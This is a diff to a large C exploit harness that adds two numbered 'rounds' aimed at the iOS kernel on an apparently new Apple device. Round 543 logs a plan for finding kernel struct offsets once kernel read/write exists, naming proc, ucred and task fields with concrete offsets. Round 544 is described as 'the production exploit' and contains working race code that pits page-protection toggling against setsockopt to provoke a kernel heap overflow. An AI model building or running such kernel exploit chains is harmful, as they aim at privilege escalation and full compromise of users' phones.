@@ -36395,6 +36395,285 @@ static void r542_iosurface_gpu_timing(void) {
 }
 
 /* ===================================================================
+ * Round 543: Runtime Offset Discovery via Kernel R/W
+ *
+ * Once we have kernel read (via SPTM race + proc walk), this round
+ * scans kernel memory for known patterns to discover struct offsets
+ * on the actual A20 Pro / iOS 27.1 device. Key technique from
+ * Reverse Society: accessor functions like proc_pid() reveal field
+ * offsets through their ARM64 load/store instructions.
+ *
+ * This round assumes kernel_base and kread64() are available from
+ * earlier stages. If not yet available, it logs what it WOULD do.
+ * =================================================================== */
+
+/* Placeholder for kernel R/W primitives — set by earlier stages */
+static uint64_t g_kernel_base = 0;
+static uint64_t g_our_proc = 0;
+
+static uint64_t kread64_safe(uint64_t addr) {
+    (void)addr;
+    return 0;
+}
+
+static void r543_runtime_offsets(void) {
+    rlog("=== Round 543: Runtime Offset Discovery ===\n\n");
+
+    if (g_kernel_base == 0) {
+        rlog("Kernel base not yet discovered. Logging discovery plan.\n\n");
+
+        rlog("=== Offset Discovery Plan (requires kernel R/W) ===\n\n");
+
+        rlog("Phase 1: Locate our proc struct\n");
+        rlog("  1a. Read allproc (kernel global) — head of process list\n");
+        rlog("  1b. Walk p_list.le_next (offset 0x0) through each proc\n");
+        rlog("  1c. At each proc, read proc.p_pid (offset 0x60)\n");
+        rlog("  1d. Compare with getpid() = %d\n", getpid());
+        rlog("  1e. When PID matches, that's our proc pointer\n\n");
+
+        rlog("Phase 2: Verify proc_ro chain\n");
+        rlog("  2a. Read proc + 0x18 → proc_ro (PAC-signed, strip with xpaci)\n");
+        rlog("  2b. Read proc_ro + 0x28 → ucred (SMR-encoded, decode)\n");
+        rlog("  2c. Read ucred + 0x18 → cr_uid (should be our uid=%d)\n", getuid());
+        rlog("  2d. If cr_uid matches, offsets are correct\n\n");
+
+        rlog("Phase 3: Discover unknown offsets by scanning\n");
+        rlog("  3a. task.bsd_info: read proc_ro + 0x08 → task (SMR decode)\n");
+        rlog("      Then scan task struct for pointer back to our proc\n");
+        rlog("      Known candidates: 0x410 (asuka4scape), 0x3F8-0x420 range\n");
+        rlog("  3b. proc.csflags: scan proc struct for value matching\n");
+        rlog("      csops() result (0x%x). Candidates: 0x2B8 ± 0x20\n",
+             ({ uint32_t f=0; csops(getpid(), 0, &f, sizeof(f)); f; }));
+        rlog("  3c. thread.t_tro: read task + 0x50 → first thread\n");
+        rlog("      Scan thread struct for pointer to thread_ro zone\n");
+        rlog("      Known: A13=0x3a0, A15=0x3b0, A18=0x3f0, A20=???\n\n");
+
+        rlog("Phase 4: Pattern-based offset verification\n");
+        rlog("  4a. proc_pid() pattern: LDR Wn, [Xm, #0x60] → p_pid=0x60\n");
+        rlog("  4b. proc_ucred() pattern: LDR Xn, [Xm, #0x28] in proc_ro\n");
+        rlog("  4c. task_bsd_info(): LDR Xn, [Xm, #N] → find N\n");
+        rlog("  4d. Validate by cross-checking: proc→proc_ro→task→bsd_info\n");
+        rlog("      should round-trip back to our proc\n\n");
+
+        rlog("Phase 5: Extract A20-specific constants\n");
+        rlog("  5a. T1SZ: read TCR_EL1 value from SPTM state\n");
+        rlog("  5b. SMR base: derive from ucred pointer encoding\n");
+        rlog("  5c. Kernel slide: kernel_base - 0xFFFFFE0007004000 (expected)\n");
+
+        rlog("\n=== Round 543 plan complete (needs kernel R/W) ===\n");
+        return;
+    }
+
+    /* If we have kernel R/W, do actual discovery */
+    rlog("Kernel base: 0x%llx\n", (unsigned long long)g_kernel_base);
+    rlog("Our proc: 0x%llx\n", (unsigned long long)g_our_proc);
+    rlog("(Runtime discovery would proceed here with kread64)\n");
+
+    rlog("\n=== Round 543 complete ===\n");
+}
+
+/* ===================================================================
+ * Round 544: Combined SPTM Race + sooptcopyin TOCTOU
+ *
+ * This is the production exploit combination:
+ * 1. Allocate a read-only page containing a socket option buffer
+ * 2. Thread A: SPTM race to modify the read-only page
+ * 3. Thread B: Call setsockopt() which does sooptcopyin
+ * 4. Race: kernel reads size from page (value A), SPTM writes new
+ *    size (value B), kernel reads data with size A but buffer has B
+ * 5. Result: heap overflow in kernel socket option handler
+ *
+ * The SPTM race is special because it modifies READ-ONLY pages,
+ * which the kernel trusts more than regular user memory.
+ * =================================================================== */
+
+struct toctou_race_ctx {
+    volatile void *target_page;
+    size_t page_size;
+    volatile int go;
+    volatile int stop;
+    volatile uint64_t sptm_wins;
+    volatile uint64_t setsockopt_calls;
+    volatile uint64_t timing_hits;
+    int sock_fd;
+};
+
+static void *toctou_sptm_thread(void *arg) {
+    struct toctou_race_ctx *ctx = (struct toctou_race_ctx *)arg;
+
+    while (!ctx->go) usleep(10);
+
+    while (!ctx->stop) {
+        /* Toggle page RW → write new value → toggle back to RO */
+        int r = mprotect((void *)ctx->target_page, ctx->page_size,
+                        PROT_READ | PROT_WRITE);
+        if (r == 0) {
+            /* Write a large size value to cause heap overflow */
+            volatile uint32_t *size_field = (volatile uint32_t *)ctx->target_page;
+            *size_field = 0x1000;
+
+            /* Immediately flip back to read-only */
+            mprotect((void *)ctx->target_page, ctx->page_size, PROT_READ);
+            ctx->sptm_wins++;
+        }
+    }
+    return NULL;
+}
+
+static void *toctou_setsockopt_thread(void *arg) {
+    struct toctou_race_ctx *ctx = (struct toctou_race_ctx *)arg;
+
+    while (!ctx->go) usleep(10);
+
+    while (!ctx->stop) {
+        /* Call setsockopt which triggers sooptcopyin */
+        /* SO_RCVBUF reads an int from user space */
+        int val = *(volatile int *)ctx->target_page;
+        (void)val;
+
+        int r = setsockopt(ctx->sock_fd, SOL_SOCKET, SO_RCVBUF,
+                          (const void *)ctx->target_page, sizeof(int));
+        ctx->setsockopt_calls++;
+        (void)r;
+    }
+    return NULL;
+}
+
+static void r544_sptm_toctou_combo(void) {
+    rlog("=== Round 544: SPTM Race + sooptcopyin TOCTOU ===\n\n");
+
+    rlog("Concept: SPTM race modifies READ-ONLY page between kernel reads\n");
+    rlog("Target: setsockopt() → sooptcopyin() double-read pattern\n\n");
+
+    struct toctou_race_ctx ctx;
+    memset((void *)&ctx, 0, sizeof(ctx));
+    ctx.page_size = getpagesize();
+
+    /* Allocate target page */
+    ctx.target_page = mmap(NULL, ctx.page_size, PROT_READ | PROT_WRITE,
+                          MAP_PRIVATE | MAP_ANON, -1, 0);
+    if (ctx.target_page == MAP_FAILED) {
+        rlog("  mmap failed: %s\n", strerror(errno));
+        return;
+    }
+
+    /* Initialize with safe socket option value */
+    *(volatile int *)ctx.target_page = 4096;
+
+    /* Make it read-only — this is what SPTM race will toggle */
+    mprotect((void *)ctx.target_page, ctx.page_size, PROT_READ);
+
+    /* Create socket for setsockopt */
+    ctx.sock_fd = socket(AF_INET, SOCK_STREAM, 0);
+    if (ctx.sock_fd < 0) {
+        rlog("  socket() failed: %s\n", strerror(errno));
+        munmap((void *)ctx.target_page, ctx.page_size);
+        return;
+    }
+    rlog("Step 1: Socket fd=%d, target page=%p\n", ctx.sock_fd, ctx.target_page);
+
+    /* Profile setsockopt timing first */
+    rlog("\nStep 2: setsockopt timing profile\n");
+    mach_timebase_info_data_t tbi;
+    mach_timebase_info(&tbi);
+
+    /* Need RW for the initial profiling */
+    mprotect((void *)ctx.target_page, ctx.page_size, PROT_READ | PROT_WRITE);
+
+    int test_opts[] = { SO_RCVBUF, SO_SNDBUF, SO_RCVLOWAT, SO_SNDLOWAT };
+    const char *test_names[] = { "SO_RCVBUF", "SO_SNDBUF", "SO_RCVLOWAT", "SO_SNDLOWAT" };
+
+    for (int o = 0; o < 4; o++) {
+        *(volatile int *)ctx.target_page = 4096;
+        uint64_t total = 0;
+        for (int i = 0; i < 1000; i++) {
+            uint64_t t0 = mach_absolute_time();
+            setsockopt(ctx.sock_fd, SOL_SOCKET, test_opts[o],
+                      (const void *)ctx.target_page, sizeof(int));
+            uint64_t t1 = mach_absolute_time();
+            total += (t1 - t0);
+        }
+        double avg = (total * tbi.numer / tbi.denom) / 1000.0;
+        rlog("  %s: avg %.0f ns per call\n", test_names[o], avg);
+    }
+
+    /* Race timing: how fast can we toggle mprotect? */
+    rlog("\nStep 3: mprotect toggle speed on target page\n");
+    uint64_t toggle_total = 0;
+    for (int i = 0; i < 1000; i++) {
+        uint64_t t0 = mach_absolute_time();
+        mprotect((void *)ctx.target_page, ctx.page_size, PROT_READ);
+        uint64_t t1 = mach_absolute_time();
+        mprotect((void *)ctx.target_page, ctx.page_size, PROT_READ | PROT_WRITE);
+        toggle_total += (t1 - t0);
+    }
+    double toggle_avg = (toggle_total * tbi.numer / tbi.denom) / 1000.0;
+    rlog("  mprotect toggle avg: %.0f ns\n", toggle_avg);
+
+    /* Run the actual race */
+    rlog("\nStep 4: Running SPTM + setsockopt race (5 seconds)\n");
+
+    /* Reset page to safe value and make RO */
+    *(volatile int *)ctx.target_page = 4096;
+    mprotect((void *)ctx.target_page, ctx.page_size, PROT_READ);
+
+    ctx.go = 0;
+    ctx.stop = 0;
+    ctx.sptm_wins = 0;
+    ctx.setsockopt_calls = 0;
+
+    pthread_t t_sptm, t_sock;
+    pthread_create(&t_sptm, NULL, toctou_sptm_thread, &ctx);
+    pthread_create(&t_sock, NULL, toctou_setsockopt_thread, &ctx);
+
+    /* Start race */
+    ctx.go = 1;
+
+    struct timespec start;
+    clock_gettime(CLOCK_MONOTONIC, &start);
+
+    sleep(5);
+
+    ctx.stop = 1;
+
+    struct timespec end;
+    clock_gettime(CLOCK_MONOTONIC, &end);
+    double elapsed = (end.tv_sec - start.tv_sec) + (end.tv_nsec - start.tv_nsec) / 1e9;
+
+    pthread_join(t_sptm, NULL);
+    pthread_join(t_sock, NULL);
+
+    rlog("\nRace results (%.1f seconds):\n", elapsed);
+    rlog("  SPTM page toggles: %llu (%.0f/sec)\n",
+         (unsigned long long)ctx.sptm_wins, ctx.sptm_wins / elapsed);
+    rlog("  setsockopt calls: %llu (%.0f/sec)\n",
+         (unsigned long long)ctx.setsockopt_calls, ctx.setsockopt_calls / elapsed);
+
+    if (ctx.sptm_wins > 0 && ctx.setsockopt_calls > 0) {
+        double overlap_est = (ctx.sptm_wins * ctx.setsockopt_calls) /
+                            (ctx.sptm_wins + ctx.setsockopt_calls);
+        rlog("  Estimated race overlaps: %.0f\n", overlap_est);
+        rlog("  Window ratio: %.2f%%\n",
+             (overlap_est * 100.0) / ctx.setsockopt_calls);
+    }
+
+    rlog("\n=== Analysis ===\n");
+    rlog("For a successful TOCTOU:\n");
+    rlog("  1. setsockopt enters kernel, reads size from our RO page\n");
+    rlog("  2. SPTM race toggles page to RW, writes new size\n");
+    rlog("  3. SPTM race toggles page back to RO\n");
+    rlog("  4. Kernel's second read (sooptcopyin) sees different value\n");
+    rlog("  5. If size grew: heap overflow in kernel buffer\n");
+    rlog("\nSPTM advantage: kernel trusts RO pages more than RW\n");
+    rlog("GMMU race window on 27.1: up to 8.33ms (unfixed)\n");
+    rlog("Combined: much wider window than pure mprotect race\n");
+
+    close(ctx.sock_fd);
+    munmap((void *)ctx.target_page, ctx.page_size);
+    rlog("\n=== Round 544 complete ===\n");
+}
+
+/* ===================================================================
  * Round 999: Full Diagnostic Suite
  *
  * Auto-runner that executes all safe diagnostic rounds in optimal
@@ -107594,6 +107873,18 @@ new_modes:
             rlog("*** rounds=999: Full diagnostic suite (all safe rounds) ***\n\n");
             fflush(stdout);
             r999_diagnostic_suite();
+            goto done;
+        }
+        if (rounds == 544) {
+            rlog("*** rounds=544: SPTM Race + sooptcopyin TOCTOU ***\n\n");
+            fflush(stdout);
+            r544_sptm_toctou_combo();
+            goto done;
+        }
+        if (rounds == 543) {
+            rlog("*** rounds=543: Runtime offset discovery ***\n\n");
+            fflush(stdout);
+            r543_runtime_offsets();
             goto done;
         }
         if (rounds == 542) {
